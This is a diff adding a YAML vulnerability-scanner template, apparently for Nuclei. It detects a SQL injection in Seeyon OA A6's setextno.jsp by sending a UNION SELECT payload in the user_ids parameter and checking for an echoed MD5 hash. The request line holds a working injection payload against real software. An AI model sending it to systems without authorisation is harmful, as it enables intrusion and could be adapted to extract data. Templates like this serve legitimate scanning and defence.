@@ -1,0 +1,28 @@
+id: seeyon-oa-setextno-sqli
+info:
+  name: Seeyon OA A6 setextno.jsp - SQL Injection
+  severity: high
+  tags:
+  - seeyon
+  - oa
+  - sqli
+  - vuln
+requests:
+- raw:
+  - 'GET /yyoa/ext/trafaxserver/ExtnoManage/setextno.jsp?user_ids=(99999)+union+all+select+1,2,(md5({{num}})),4# HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{{md5({{num}})}}'
+  - type: status
+    status:
+    - 200
